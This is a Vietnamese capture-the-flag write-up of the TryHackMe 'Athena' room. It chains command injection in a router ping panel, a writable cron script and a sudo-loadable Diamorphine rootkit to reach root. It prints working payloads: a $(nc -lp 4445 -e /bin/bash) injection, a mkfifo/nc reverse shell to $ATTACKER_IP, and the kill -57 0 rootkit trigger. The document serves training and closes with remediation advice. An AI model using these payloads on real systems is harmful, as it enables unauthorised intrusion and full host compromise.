@@ -1,0 +1,132 @@
+---
+title: 'Athena'
+description: 'Một trang ping router lọc ;&| nhưng bị đánh bại bằng command substitution cho một bind shell www-data; một script backup www-data ghi được chạy bởi cron chuyển sang athena, và một rootkit LKM Diamorphine nạp được qua sudo bị kích bằng một kill signal để thành root.'
+date: 2026-03-07
+platform: tryhackme
+room: 'Athena'
+roomUrl: 'https://tryhackme.com/room/4th3n4'
+difficulty: medium
+tags:
+  - 'web'
+  - 'smb'
+  - 'command-injection'
+  - 'reverse-engineering'
+  - 'linux'
+  - 'privesc'
+vulnClasses:
+  - 'insecure command execution'
+  - 'writable scheduled task'
+  - 'insecure sudo configuration'
+translation: done
+draft: false
+---
+
+_Hướng dẫn giải phòng "Athena" trên TryHackMe. Một note trên SMB trỏ tới một router ping panel có command injection; blacklist của nó chặn_ _`;`\*\*,_ _`&`_ _và_ _`|`_ _nhưng không chặn command substitution, nên_ _`$(...)`_ _cho một bind shell dưới www-data. Một script backup www-data ghi được, chạy bởi cron của athena, chuyển user, và một rootkit LKM Diamorphine nạp được qua sudo bị kích bằng một kill signal để thành root._
+
+> Athena là một challenge huấn luyện hợp pháp trên TryHackMe; mọi thao tác ở đây đều thực hiện trên mục tiêu luyện tập được cấp phép. Box này dùng flag dạng giá trị trần; cả hai flag hiển thị dưới dạng `<redacted>` — có thật trên máy, giấu đi ở đây.
+
+---
+
+### **TL;DR**
+
+<Callout type="tldr">
+
+Một **SMB** share `public` NULL-session chứa một note trỏ tới **`/myrouterpanel`** → form ping **dính command injection**, nhưng `;`, `&` và `|` kích “Attempt hacking!” → bypass bằng **command substitution** `$(...)` để chạy một bind shell `nc` → kết nối để có shell dưới **www-data** → `pspy` cho thấy một cron chạy `/usr/share/backup/backup.sh` dưới **athena (UID 1001)**, và script **ghi được bởi www-data** → ghi đè nó bằng một reverse shell để có shell dưới **athena** (user flag) → `sudo -l` cho phép `insmod /mnt/.../secret/venom.ko`, chính là **rootkit LKM Diamorphine** → nạp nó và chạy `kill -57 0` (signal `0x39`) để kích `give_root` và thành **root**.
+
+</Callout>
+
+### **Mục tiêu**
+
+```text
+export IP=<target-ip>
+export ATTACKER_IP=<your-ip>
+```
+
+`nmap` cho thấy SSH, Apache, và Samba:
+
+```text
+22/tcp   open  ssh    OpenSSH 8.2p1 Ubuntu
+80/tcp   open  http   Apache 2.4.41   # Athena - Gods of olympus
+139/445  open  smb    Samba 4.15.13
+```
+
+Một phiên SMB NULL đọc `public/msg_for_administrator.txt`, nêu một path app ẩn: **`/myrouterpanel`** (một công cụ ping).
+
+### **Lỗ hổng**
+
+Điểm vào là một **command injection** kinh điển sau một blacklist yếu, và privesc kết chuỗi một script cron ghi được với một rootkit nạp được qua sudo.
+
+<Callout type="insight">
+
+Ping panel lọc các ký tự nối lệnh hiển nhiên (`;`, `&`, `|`) nhưng không lọc **command substitution**: `$(...)` chạy nội dung bên trong và đưa kết quả ngược lại. Nên `127.0.0.1 -c1$(sleep 5)` trễ năm giây — bằng chứng thực thi — và `127.0.0.1 -c1$(nc -lp 4445 -e /bin/bash)` mở một bind shell. Một blacklist quên `$()` (và backtick) không phải là phòng thủ.
+
+</Callout>
+
+### **Bước 1 — command substitution → bind shell dưới www-data**
+
+```text
+# in the ping 'ip' field (confirm with sleep first):
+127.0.0.1 -c1$(sleep 5)
+127.0.0.1 -c1$(nc -lp 4445 -e /bin/bash)
+nc $IP 4445   # -> uid=33(www-data)
+```
+
+### **Bước 2 — script cron ghi được → shell dưới athena (user flag)**
+
+`pspy` bắt được cron của athena, và script nó chạy ghi được bởi www-data:
+
+```text
+CMD: UID=1001 | /bin/bash /usr/share/backup/backup.sh
+# -rwxr-xr-x 1 www-data athena /usr/share/backup/backup.sh   (writable by www-data)
+```
+
+Thay nó bằng một reverse shell và chờ lần chạy kế tiếp:
+
+```text
+echo 'rm -f /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc $ATTACKER_IP 4446 >/tmp/f' > /usr/share/backup/backup.sh
+nc -lvnp 4446   # -> shell as athena
+athena@routerpanel:~$ cat user.txt   # <redacted>
+```
+
+### **Bước 3 — sudo insmod một rootkit Diamorphine → root**
+
+```text
+athena@routerpanel:~$ sudo -l
+# (root) NOPASSWD: /usr/sbin/insmod /mnt/.../secret/venom.ko
+```
+
+Reverse `venom.ko` (Ghidra) nhận diện nó là **Diamorphine**, một rootkit LKM hook syscall `kill`: signal `0x3f` (63) bật/tắt ẩn, và signal `0x39` (57) gọi `give_root`. Nạp nó và gửi signal thần kỳ:
+
+```text
+sudo /usr/sbin/insmod /mnt/.../secret/venom.ko
+kill -63 0    # (optional) unhide the module -> lsmod shows 'venom'
+kill -57 0    # give_root
+id            # uid=0(root)
+cat /root/root.txt   # <redacted>
+```
+
+### **Tác động**
+
+<Callout type="critical">
+
+**Nghiêm trọng — CVSS 3.1 \~9.8** (`AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H`). Một command injection chưa xác thực trong router panel cho một shell dưới www-data. Một script www-data ghi được, chạy bởi cron của athena, chuyển user, và một luật sudo nạp một kernel rootkit phân tích được (Diamorphine) trao root tức thì qua một kill signal — xâm phạm hoàn toàn host.
+
+</Callout>
+
+### **Khuyến nghị khắc phục**
+
+<Callout type="fix">
+
+- **Không đưa input người dùng vào shell.** Xác minh host và gọi API; một blacklist bỏ sót `$()`/backtick là vô dụng — dùng allow-list.
+- **Sửa quyền script.** Một script chạy bởi cron dưới `athena` không được phép ghi bởi `www-data`.
+- **Không bao giờ cho** **`sudo insmod`** **module tuỳ ý.** Nạp một kernel module tương đương kiểm soát root/kernel đầy đủ; ở đây nó đúng nghĩa là một rootkit. Gỡ luật đó.
+
+</Callout>
+
+### **Bài học rút ra**
+
+- **`$()`** **đánh bại blacklist** **`;&|`\*\***.\*\* Command substitution và backtick là bypass hiển nhiên.
+- **Script cron ghi được là một pivot.** Kiểm tra chủ sở hữu của bất cứ thứ gì `pspy` cho thấy chạy theo lịch.
+- **`sudo insmod`** **là root-và-hơn-thế.** Một module nạp được chạy trong kernel; phân tích nó ở đây lộ ra một signal `give_root` của Diamorphine.
+
+Athena là một chuỗi web-tới-kernel gọn gàng kết thúc ở một rootkit đời thực. Cảm ơn đã đọc.
